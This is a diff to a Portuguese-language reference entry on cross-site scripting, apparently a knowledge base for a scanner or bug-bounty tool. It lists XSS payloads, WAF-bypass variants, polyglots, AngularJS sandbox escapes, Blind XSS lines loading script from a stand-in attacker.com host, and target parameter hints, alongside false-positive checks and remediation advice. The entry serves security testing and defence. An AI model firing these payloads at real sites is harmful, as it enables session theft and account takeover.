@@ -10,9 +10,11 @@ vrt_id: "cross_site_scripting_xss.reflected_xss"
 ---
 
 ## Summary
+
 Entrada do usuário é inserida sem codificação adequada em HTML, atributos, JavaScript ou URL, permitindo executar script no navegador da vítima e roubar sessão, tokens e dados.
 
 ## Description
+
 XSS ocorre quando a aplicação reflete ou armazena dados controlados pelo atacante sem escape para o contexto correto. Tipos:
 
 - **Refletido:** payload na requisição é devolvido na resposta (busca, erro, parâmetro de URL).
@@ -23,6 +25,7 @@ XSS ocorre quando a aplicação reflete ou armazena dados controlados pelo ataca
 O contexto importa: HTML (`<div>...</div>`), atributo (`value="..."`), JavaScript (`var x='...'`), URL (`href="..."`), CSS e JSON. Cada contexto exige codificação diferente. CSP e `HttpOnly` reduzem impacto, mas não substituem output encoding.
 
 ## Impact
+
 - Roubo de cookies de sessão (se não `HttpOnly`) e tokens em `localStorage`.
 - Ações em nome da vítima, CSRF bypass e account takeover.
 - Defacement, phishing e distribuição de malware.
@@ -31,6 +34,7 @@ O contexto importa: HTML (`<div>...</div>`), atributo (`value="..."`), JavaScrip
 - Impacto CRITICAL em stored/admin; refletido pode ser MEDIUM/HIGH.
 
 ## Payloads and Bypasses
+
 ```html
 <!-- HTML -->
 <script>alert(document.domain)</script>
@@ -67,6 +71,7 @@ vbscript:msgbox(1)
 ```
 
 WAF bypass:
+
 ```text
 # Case e quebra de tags
 <ScRiPt>alert(1)</sCrIpT>
@@ -97,6 +102,7 @@ WAF bypass:
 ```
 
 Blind XSS:
+
 ```html
 <script src="https://attacker.com/x.js"></script>
 "><script src=//attacker.com/x.js></script>
@@ -104,6 +110,7 @@ Blind XSS:
 ```
 
 WAF bypass avancado (fontes: xsswafbypss.txt, xss.txt):
+
 ```text
 # Caracteres Unicode math (bypass de filtro por nome de tag)
 "><svg+onload=confirm(cookie)>
@@ -154,6 +161,7 @@ login?redirectUrl=javascript%3avar{a%3aonerror}%3d{a%3aalert}%3bthrow%2520docume
 ```
 
 Polyglots universais (fontes: xsspollygots.txt):
+
 ```text
 # Polyglot multi-contexto: HTML, atributo, script, URL, style, textarea, title, comment
 jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\x3csVg/<sVg/oNloAd=alert()//>\x3e
@@ -169,6 +177,7 @@ jaVasCript:/*-/*`/*\`/*'/*"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</
 ```
 
 Angular/Vue template injection:
+
 ```text
 # AngularJS sandbox bypass
 {{constructor.constructor('alert(1)')()}}
@@ -183,6 +192,7 @@ Angular/Vue template injection:
 ```
 
 Event handlers incomuns (bypass de WAF que filtra onclick/onerror/onload):
+
 ```text
 onpointerrawupdate, onauxclick, onformdata, onbeforetoggle
 onpointerenter, ontoggle, onpointerover, onsecuritypolicyviolation
@@ -192,6 +202,7 @@ onanimationend, ontransitionend, onwheel, ongotpointercapture
 Casos reais e mentalidade de ataque (RWBH): Twitter (stored XSS em perfis/tweets), Yahoo (parâmetros de busca refletidos) e Uber (painéis de suporte) mostram que o contexto dita o payload; o atacante testa HTML, atributo, JavaScript, URL e DOM.
 
 ## Target Context (Crawler Hints)
+
 - **Parâmetros comuns:** `q`, `s`, `search`, `query`, `name`, `message`, `comment`, `content`, `title`, `description`, `url`, `redirect`, `next`, `callback`, `lang`, `theme`, `error`, `file`, `email`.
 - **Paths comuns:** `/search`, `/login`, `/profile`, `/comments`, `/messages`, `/upload`, `/error`, `/redirect`, `/api/*`, `/admin`, `/support`.
 - **Sinais:** entrada refletida sem escape; `innerHTML`/`document.write`; `eval`; `postMessage` sem validação; CSP ausente ou permissiva; resposta com `text/html` para entrada do usuário.
@@ -214,6 +225,7 @@ Casos reais e mentalidade de ataque (RWBH): Twitter (stored XSS em perfis/tweets
 **Fontes**: CVE List v5 (cvelistV5), NVD, advisories dos vendors.
 
 ## Escalation Techniques
+
 XSS raramente é o fim -- é o vetor inicial para ataques de maior impacto:
 
 - **Account takeover:** roubo de cookies de sessão (se não `HttpOnly`) ou tokens em `localStorage` via `document.cookie` / `localStorage.getItem()`. O atacante hijacka a sessão da vítima.
@@ -227,6 +239,7 @@ XSS raramente é o fim -- é o vetor inicial para ataques de maior impacto:
 Ao avaliar impacto, considere: quem é o público afetado (admin vs usuário comum), quais dados são acessíveis na página, e se o XSS pode ser encadeado com outras vulnerabilidades.
 
 ## Hunting Methodology
+
 Processo passo a passo para identificar XSS:
 
 1. **Identificar pontos de entrada:** buscar campos de input, parâmetros de URL, fragmentos (`#`), pathnames, e headers que são refletidos na resposta. Não se limitar a campos de texto -- dropdowns e campos numéricos podem ser manipulados via proxy.
@@ -248,6 +261,7 @@ Processo passo a passo para identificar XSS:
    - Schemes especiais (`javascript:`, `data:`).
 
 ## False Positive Indicators
+
 Sinais de que a reflexão detectada pelo scanner **não é XSS explorável**:
 
 - **Reflexão em JSON/RSC flight data:** `<` é escape JSON, não `<` no DOM. Frameworks como Next.js serializam searchParams em RSC payload com unicode escapes -- o browser nunca interpreta como HTML.
@@ -262,6 +276,7 @@ Sinais de que a reflexão detectada pelo scanner **não é XSS explorável**:
 **Caso real (prostaff.gg):** scanner reportou 3 XSS CRITICAL em `/search`, `/filter`, `/api/search`. Validação revelou: todas retornavam 404, reflexão era em RSC flight data com `<`, CSP tinha `nonce + strict-dynamic`. Zero dos findings era explorável.
 
 ## Recommendation
+
 1. Codificar a saída conforme o contexto (HTML entity, attribute, JavaScript, URL, CSS) usando funções nativas do framework.
 2. Nunca inserir entrada do usuário em `innerHTML`, `document.write`, `eval`, `Function`, `setTimeout(string)`; usar `textContent` e APIs seguras.
 3. Aplicar CSP restritiva com nonce/hash e sem `unsafe-inline`/`unsafe-eval`.
@@ -270,14 +285,18 @@ Sinais de que a reflexão detectada pelo scanner **não é XSS explorável**:
 6. Usar frameworks com autoescape (React, Angular, Vue, Thymeleaf) e revisar `dangerouslySetInnerHTML`/`v-html`.
 7. Sanitizar `postMessage` (validar `origin` e schema) e evitar sinks DOM.
 8. Exemplo Java/Spring:
+
 ```java
 // Thymeleaf escapa por padrão
 <p th:text="${comment}">...</p>
 // Nunca usar th:utext com entrada do usuário
 ```
-9. Exemplo Node:
+
+1. Exemplo Node:
+
 ```js
 const DOMPurify = require('dompurify');
 const clean = DOMPurify.sanitize(userHtml, {ALLOWED_TAGS: ['b', 'i', 'p']});
 ```
-10. Testar com payloads em todos os contextos e manter regressão no CI.
+
+1. Testar com payloads em todos os contextos e manter regressão no CI.
